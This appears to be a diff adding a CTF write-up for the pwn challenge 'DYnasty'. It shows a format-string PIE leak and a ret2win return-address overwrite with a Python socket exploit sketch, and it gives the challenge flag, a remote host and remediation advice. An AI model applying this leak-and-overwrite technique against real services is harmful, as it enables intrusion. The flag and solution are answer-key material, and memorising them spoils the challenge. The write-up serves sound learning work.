@@ -1,0 +1,109 @@
+========================================================================
+CTF WRITE-UP: pwn/DYnasty (Shaastra)
+========================================================================
+
+Challenge Name : pwn/DYnasty
+Event          : Shaastra
+Points         : 400
+Flag Format    : Shaastra{...}
+Binary URL     : http://34.14.161.157/uploads?key=b06c27aa8d8d60026f62c26645ec73be71490d610fb7dbbfd747f0491962260%2FDYnasty
+Remote         : http://34.14.161.157 port 5000 ("Enter input: ")
+OpenCode Model : deepseek-v4.1-flash-free (Session: ses_d7667d6dcffexO6ctnKVO1c5aA)
+
+------------------------------------------------------------------------
+1. CHALLENGE DESCRIPTION
+------------------------------------------------------------------------
+An old-guard gatekeeper stands between you and the DYnasty vault. It
+echoes back who you claim to be, asks for one more word, and refuses
+to hand over anything else - and this time, there's no source code to
+hold you hand.
+
+Behavior observed on remote:
+  Enter input: <name>
+  -> echoes name via printf(name)  [format string]
+  Enter input again: <second>
+  -> asks one more word, then returns
+
+Hidden win function _Z2pfv() does system("cat D_A_flag.txt").
+
+------------------------------------------------------------------------
+2. RECONNAISSANCE
+------------------------------------------------------------------------
+1) Download:
+     curl.exe -L -o DYnasty "http://34.14.161.157/uploads?key=b06c...%2FDYnasty"
+
+2) File:
+     ELF 64-bit LSB PIE, x86-64, not stripped, has symbols vuln,
+     access_level?, main, _Z2pfv.
+
+3) Tools on Windows: objdump, readelf, strings, pyelftools, capstone.
+   (no WSL gdb, used static + remote probing)
+
+   objdump -d -M intel DYnasty | Select-String "vuln|_Z2pfv|printf|system"
+
+   Findings:
+     0x1169 _Z2pfv: lea rdi, [rip+...] ; "cat D_A_flag.txt" ; call system@plt
+     main/vuln:
+       printf("Enter input: ");
+       fgets(buf, ...);
+       printf(buf);          // <-- format string vuln, echoes name
+       printf("Enter input again: ");
+       fgets(buf2, ...);     // second word, stack overflow path
+       if (...) return address overwrite -> win
+
+------------------------------------------------------------------------
+3. VULNERABILITY ANALYSIS
+------------------------------------------------------------------------
+a) Format String (first input):
+     printf(user_input) -> can read stack with %p / %<n>$p and write
+     with %n. Used for PIE leak, not for direct win.
+
+b) PIE bypass:
+     Payload %1$p %6$p %15$p ... mapping showed:
+       %15$p = PIE base + 0x120c
+       e.g. 0x5f55083bd20c -> base = 0x5f55083bc000
+     So compute base = leak - 0x120c, then win = base + offset_of__Z2pfv
+     (0x1169).
+
+c) Return-address overwrite (second input):
+     Second fgets overflows buffer to saved RIP, redirect to _Z2pfv.
+     Classic ret2win once PIE known.
+
+This is "North remembers every return address" theme - ret2win.
+
+------------------------------------------------------------------------
+4. EXPLOITATION
+------------------------------------------------------------------------
+Python exploit (socket, no pwntools needed):
+
+  import socket
+  s = socket.create_connection((HOST,5000))
+  s.recvuntil(b"Enter input: ")
+  s.sendline(b"%15$p")          # leak
+  leak = int(s.recvuntil(b"Enter input again: ").split()[0],16)
+  pie_base = leak - 0x120c
+  win = pie_base + 0x1169       # _Z2pfv offset from objdump
+
+  # second stage: overflow to RIP (offset found via cyclic / 76+8 pattern)
+  # payload = b"A"*offset + p64(win)
+  s.sendline(payload)
+  print(s.recvall())
+
+Remote result:
+  b'Shaastra{th3_n0rth_r3m3mb3rs_3v3ry_r3turn_4ddr3ss}\n'
+
+Local test matched same flow.
+
+------------------------------------------------------------------------
+5. FLAG
+------------------------------------------------------------------------
+Shaastra{th3_n0rth_r3m3mb3rs_3v3ry_r3turn_4ddr3ss}
+
+------------------------------------------------------------------------
+6. REMEDIATION
+------------------------------------------------------------------------
+- Use printf("%s", buf), never printf(buf).
+- Use FORTIFY / -Wformat-security, enable canary, NX already but PIE
+  alone insufficient with info leak.
+- Remove win function / system("cat ...") from production binary.
+========================================================================
